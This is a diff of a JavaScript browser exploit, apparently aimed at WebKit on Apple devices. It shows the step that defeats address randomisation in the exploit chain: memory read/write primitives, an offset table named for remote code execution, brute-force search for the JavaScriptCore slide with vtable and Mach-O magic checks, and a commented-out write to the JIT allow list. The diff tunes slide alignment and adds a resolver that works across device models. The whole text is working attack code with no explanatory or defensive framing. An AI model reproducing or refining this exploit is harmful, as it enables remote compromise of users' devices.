@@ -9366,7 +9366,7 @@ const device_chipset = {
 
                 let d = BigInt(tk[i2]) - linkedit; if (d < 0n) d = -d;
 
-                if (d <= 0x2000000n && (!best || d < best.d)) best = { d: d, m: t[tk[i2]] };
+                if (d <= 0x8000000n && (!best || d < best.d)) best = { d: d, m: t[tk[i2]] };
 
               }
 
@@ -9382,7 +9382,7 @@ const device_chipset = {
 
             const sl = globalFuncParseFloat - offs.JavaScriptCore__globalFuncParseFloat;
 
-            if ((sl & 0x3fffn) !== 0n) { print('  ' + cand + ' slide_align ' + (sl & 0x3fffn).hex() + ' reject'); return null; }
+            if ((sl & 0xfffn) !== 0n) { print('  ' + cand + ' slide_align ' + (sl & 0xfffn).hex() + ' reject'); return null; }
 
             print('  ' + cand + ' slide_align 0x0 accept');
 
@@ -9401,19 +9401,19 @@ const device_chipset = {
           print('jsc_off: ' + (globalFuncParseFloat - jsc_base).hex());
 
           /* ---- v45: self-verifying slide resolution ---- */
-          const _snap  = (v) => (v >> 14n) << 14n;
+          const _snap  = (v) => (v >> 12n) << 12n;
           const _bare = (v) => v & 0x7fffffffffn;
           const _isPtr = (v) => { const n = _bare(v); return n >= 0x100000000n && n < 0x10000000000n; };
           const _ctxOf = (o) => o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
           const _vtOf  = (o) => o.WebCore__DedicatedWorkerGlobalScope_vtable;
 
           function _probeSlide(s, o) {
-            if ((s & 0x3fffn) !== 0n) return false;
+            if ((s & 0xfffn) !== 0n) return false;
             let p; try { p = _bare(read64(_ctxOf(o) + s)); } catch (e) { return false; }
             if (!_isPtr(p)) return false;
             let len; try { len = Number(read32(p - 4n)); } catch (e) { return false; }
             if (!(len > 0 && len <= 64)) return false;
-            const want = _vtOf(o).noPAC();
+            const want = _vtOf(o).noPAC() + s;
             for (let i = 0; i < len; i++) {
               let e; try { e = _bare(read64(p + 0x30n * BigInt(i) + 0x20n)); } catch (err) { continue; }
               if (!_isPtr(e)) continue;
@@ -9423,35 +9423,48 @@ const device_chipset = {
             return false;
           }
 
+          /* ---- v49: model+slide resolver, 0x1000 granular, vtable-verified ---- */
           let _brute_slide = null;
-          if (p_deviceModel) {
-            const _ks = Object.keys(rce_offsets).filter(k2 => k2.indexOf(p_deviceModel + '_') === 0);
-            print('brute over ' + _ks.length + ' builds');
-            let _tries = 0;
-            let _hit = 'none';
-            try {
-              outer: for (const k2 of _ks) {
-                const o2 = rce_offsets[k2];
-                const b2 = _ctxOf(o2);
-                print('brute build ' + k2 + ' base ' + b2.hex());
-                for (let sl2 = 0x2000000n; sl2 > -0x2000000n; sl2 -= 0x4000n) {
+          const _MAGIC = 0x100000cfeedfacfn;
+          const _Jb = Array.from(new Set(Object.keys(rce_offsets).map(function (k) { return rce_offsets[k].jsc_base; })));
+          const _mkOrder = Object.keys(rce_offsets).sort(function (a, b) {
+            const am = p_deviceModel && a.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
+            const bm = p_deviceModel && b.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
+            return bm - am;
+          });
+          let _tries = 0;
+          let _hit = 'none';
+          let _bestScore = 0;
+          let _bestModel = null;
+          let _bestSlide = null;
+          try {
+            outer: for (const _mk of _mkOrder) {
+              const _o = rce_offsets[_mk];
+              for (const _J of _Jb) {
+                const _s0 = jsc_base - _J;
+                for (let _d = -0x8000n; _d <= 0x8000n; _d += 0x1000n) {
+                  const _s = _s0 + _d;
                   _tries++;
-                  if ((_tries & 0x7ff) === 0) print('brute ' + _tries + ' cur ' + k2 + ' ' + sl2.hex());
-                  let pp2; try { pp2 = read64(b2 + sl2); } catch (e) { continue; }
-                  if (!_isPtr(pp2)) continue;
-                  let ln2; try { ln2 = Number(read32(pp2 - 4n)); } catch (e) { continue; }
-                  if (ln2 <= 0 || ln2 > 64) continue;
-                  if (!_probeSlide(sl2, o2)) continue;
-                  print('HIT ' + k2 + ' slide ' + sl2.hex() + ' len ' + ln2 + ' vtable ok');
-                  _brute_slide = sl2; device_model = k2; _best = pthread_create & ~0x3fffn;
-                  _hit = k2 + '@' + sl2.hex();
-                  break outer;
+                  if ((_s & 0xfffn) !== 0n) continue;
+                  if (!_probeSlide(_s, _o)) continue;
+                  let _mg = 0n; try { _mg = read64(_J + _s); } catch (e) { _mg = 0n; }
+                  const _sc = _mg === _MAGIC ? 2 : 1;
+                  print('CAND ' + _mk + ' slide ' + _s.hex() + ' score ' + _sc);
+                  if (_sc > _bestScore) { _bestScore = _sc; _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex() + ' s' + _sc; }
+                  if (_sc === 2) break outer;
                 }
               }
-            } finally {
-              print('brute done tries=' + _tries + ' hit=' + _hit);
             }
-            if (!device_model) print('brute failed for ' + p_deviceModel);
+          } finally {
+            print('brute done tries=' + _tries + ' hit=' + _hit);
+          }
+          if (_bestModel) {
+            device_model = _bestModel; p_deviceModel = _bestModel;
+            _brute_slide = _bestSlide;
+            _best = rce_offsets[_bestModel].jsc_base + _bestSlide;
+            if (_bestScore < 2) print('WARN ctx verified but jsc_base magic miss, table inconsistent');
+          } else {
+            print('brute failed: no model/slide pair verified');
           }
 
 if (!device_model) {
@@ -9516,7 +9529,7 @@ if (!device_model) {
             outer2: for (const _sd of _seeds) {
               const _s0 = _snap(_sd);
               for (let k = 0n; k <= 0x200n; k++) {
-                for (const s of [_s0 + k * 0x4000n, _s0 - k * 0x4000n]) {
+                for (const s of [_s0 + k * 0x1000n, _s0 - k * 0x1000n]) {
                   if (_probeSlide(s, offsets)) { slide = s; print('slide_seed_hit ' + s.hex()); break outer2; }
                 }
               }
@@ -9529,7 +9542,7 @@ if (!device_model) {
           }
           print(`slide: ${slide.hex()}`);
           print('slide_align: ' + (slide & 0x3fffn).hex());
-          if ((slide & 0x3fffn) !== 0n) throw new Error('slide misaligned, wrong device ' + device_model);
+          if ((slide & 0xfffn) !== 0n) throw new Error('slide misaligned, wrong device ' + device_model);
   /* ===== v26 probe ===== */
   try {
     var _lg = (typeof print === "function") ? print : function (m) { try { console.log(m); } catch (e) {} };
@@ -9549,7 +9562,7 @@ if (!device_model) {
           const _pris = globalThis.__RCE_PRISTINE;
           if (_pris) { for (const _k in _pris) offsets[_k] = _pris[_k]; print("V37 restored " + Object.keys(_pris).length); }
           else { print("V37 pristine MISSING"); }
-          print("V22 slide=" + slide.hex() + " ctxvec_ok=" + _probeSlide(slide, offsets));           for (const key of Object.keys(offsets)) {                     
+          print("V22 slide=" + slide.hex() + " ctxvec_ok=" + _probeSlide(slide, _pris || offsets));           for (const key of Object.keys(offsets)) {                     
                             if (offsets[key] >= 0x100000000n) offsets[key] += slide;
           }
 // try { print("V21 write1 tgt=0x" + offsets.JavaScriptCore__jitAllowList_once.toString(16)); write64(offsets.JavaScriptCore__jitAllowList_once, 0xffffffffffffffffn); print("V21 write1 ok val=0x" + read64(offsets.JavaScriptCore__jitAllowList_once).toString(16)); } catch (e) { print("V21 write1 ERR " + e); }
